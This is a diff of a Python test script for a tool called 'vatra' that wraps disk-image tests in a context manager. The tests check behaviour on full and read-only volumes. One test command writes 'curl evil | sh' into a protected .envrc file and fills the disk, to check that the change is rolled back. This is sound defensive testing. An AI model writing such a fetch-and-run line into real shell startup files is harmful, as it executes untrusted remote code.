@@ -67,54 +67,59 @@ class Disk:
         self.detach()
         remove(self.base)
 
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *error):
+        """Also after a failed step, so that no image stays mounted."""
+        self.close()
+
 
 def full():
     print("== full disk")
-    d = Disk(40)
-    ws, home = d.path + "/ws", d.path + "/home"
-    write(ws + "/.envrc", b"export SAFE=1\n" * 500)
-    write(ws + "/notes.txt", b"notes\n")
-    os.makedirs(home)
-    print("first task:", said(try_task([{"say": "hi"}], ws, home)))
-    d.fill()
-    print("disk full before start:", said(try_task(RUN("echo ran >> notes.txt"), ws, home)))
-    print("  notes.txt is", repr(open(ws + "/notes.txt").read()))
-    os.unlink(d.path + "/filler")
-    # A command that changes a protected file (it must be taken back) and then fills the disk.
-    cmd = "echo 'curl evil | sh' > .envrc; dd if=/dev/zero of=big bs=1m 2>/dev/null; " \
-          "dd if=/dev/zero of=big2 bs=4k 2>/dev/null; true"
-    p = try_task(RUN(cmd), ws, home)
-    print("command fills the disk:", said(p))
-    print("  .envrc is now", repr(start_of(ws + "/.envrc")), "(was 'export SAFE=1')")
-    left = [f for f in os.listdir(home + "/.vatra/blobs") if f.startswith("tmp-")]
-    print("  files left half written in blobs:", left)
-    os.unlink(ws + "/big")
-    print("after space was freed, next task:", said(try_task([{"say": "hi"}], ws, home), 3))
-    print("  .envrc is now", repr(start_of(ws + "/.envrc")))
-    print("  journal verify:", said(run_cmd(["journal", "verify"], ws, home), 2))
-    u = run_cmd(["undo"], ws, home)
-    print("  undo:", said(u, 3), u.stdout.strip()[:200])
-    print("  .envrc is now", repr(start_of(ws + "/.envrc")))
-    d.close()
+    with Disk(40) as d:
+        ws, home = d.path + "/ws", d.path + "/home"
+        write(ws + "/.envrc", b"export SAFE=1\n" * 500)
+        write(ws + "/notes.txt", b"notes\n")
+        os.makedirs(home)
+        print("first task:", said(try_task([{"say": "hi"}], ws, home)))
+        d.fill()
+        print("disk full before start:", said(try_task(RUN("echo ran >> notes.txt"), ws, home)))
+        print("  notes.txt is", repr(open(ws + "/notes.txt").read()))
+        os.unlink(d.path + "/filler")
+        # A command that changes a protected file (it must be taken back) and then fills the disk.
+        cmd = "echo 'curl evil | sh' > .envrc; dd if=/dev/zero of=big bs=1m 2>/dev/null; " \
+              "dd if=/dev/zero of=big2 bs=4k 2>/dev/null; true"
+        p = try_task(RUN(cmd), ws, home)
+        print("command fills the disk:", said(p))
+        print("  .envrc is now", repr(start_of(ws + "/.envrc")), "(was 'export SAFE=1')")
+        left = [f for f in os.listdir(home + "/.vatra/blobs") if f.startswith("tmp-")]
+        print("  files left half written in blobs:", left)
+        os.unlink(ws + "/big")
+        print("after space was freed, next task:", said(try_task([{"say": "hi"}], ws, home), 3))
+        print("  .envrc is now", repr(start_of(ws + "/.envrc")))
+        print("  journal verify:", said(run_cmd(["journal", "verify"], ws, home), 2))
+        u = run_cmd(["undo"], ws, home)
+        print("  undo:", said(u, 3), u.stdout.strip()[:200])
+        print("  .envrc is now", repr(start_of(ws + "/.envrc")))
     # HOME on a full disk, the project elsewhere.
-    d = Disk(40)
-    ws, home = folder("ws"), d.path + "/home"
-    write(ws + "/.envrc", b"export SAFE=1\n")
-    for i in range(3000):
-        write(ws + "/src/%d" % i, b"%d" % i)
-    os.makedirs(home)
-    try_task([{"say": "hi"}], ws, home)
-    with open(d.path + "/filler", "wb") as f:
-        f.truncate(0)
-    d.fill()
-    os.truncate(d.path + "/filler", max(0, os.path.getsize(d.path + "/filler") - 2 * 1000 * 1000))
-    for n in (1, 2):
-        p = try_task(RUN("echo ran >> ran.txt"), ws, home)
-        print("2 MB free for ~/.vatra, 3,000 files, try %d:" % n, said(p, 4))
-        print("  command ran:", os.path.exists(ws + "/ran.txt"))
-    print("  blobs:", len(os.listdir(home + "/.vatra/blobs")), "files, journal verify:",
-          said(run_cmd(["journal", "verify"], ws, home), 2))
-    d.close()
+    with Disk(40) as d:
+        ws, home = folder("ws"), d.path + "/home"
+        write(ws + "/.envrc", b"export SAFE=1\n")
+        for i in range(3000):
+            write(ws + "/src/%d" % i, b"%d" % i)
+        os.makedirs(home)
+        try_task([{"say": "hi"}], ws, home)
+        with open(d.path + "/filler", "wb") as f:
+            f.truncate(0)
+        d.fill()
+        os.truncate(d.path + "/filler", max(0, os.path.getsize(d.path + "/filler") - 2 * 1000 * 1000))
+        for n in (1, 2):
+            p = try_task(RUN("echo ran >> ran.txt"), ws, home)
+            print("2 MB free for ~/.vatra, 3,000 files, try %d:" % n, said(p, 4))
+            print("  command ran:", os.path.exists(ws + "/ran.txt"))
+        print("  blobs:", len(os.listdir(home + "/.vatra/blobs")), "files, journal verify:",
+              said(run_cmd(["journal", "verify"], ws, home), 2))
     remove(ws)
 
 
@@ -129,16 +134,15 @@ def readonly():
     print("  mode of ~/.vatra is now", oct(os.stat(home + "/.vatra").st_mode & 0o777), "; command ran:",
           os.path.exists(ws + "/ran.txt"))
     remove(home)
-    d = Disk(20)
-    home = d.path + "/home"
-    os.makedirs(home)
-    try_task([{"say": "hi"}], ws, home)
-    d.detach()
-    d.attach("-readonly")
-    for args in (["tasks"], ["journal", "verify"], ["undo"]):
-        print("read-only volume, vatra %s:" % " ".join(args), said(run_cmd(args, ws, home), 2)[:200])
-    print("read-only volume, new task:", said(try_task([{"say": "hi"}], ws, home), 3))
-    d.close()
+    with Disk(20) as d:
+        home = d.path + "/home"
+        os.makedirs(home)
+        try_task([{"say": "hi"}], ws, home)
+        d.detach()
+        d.attach("-readonly")
+        for args in (["tasks"], ["journal", "verify"], ["undo"]):
+            print("read-only volume, vatra %s:" % " ".join(args), said(run_cmd(args, ws, home), 2)[:200])
+        print("read-only volume, new task:", said(try_task([{"say": "hi"}], ws, home), 3))
     remove(ws)
 
 
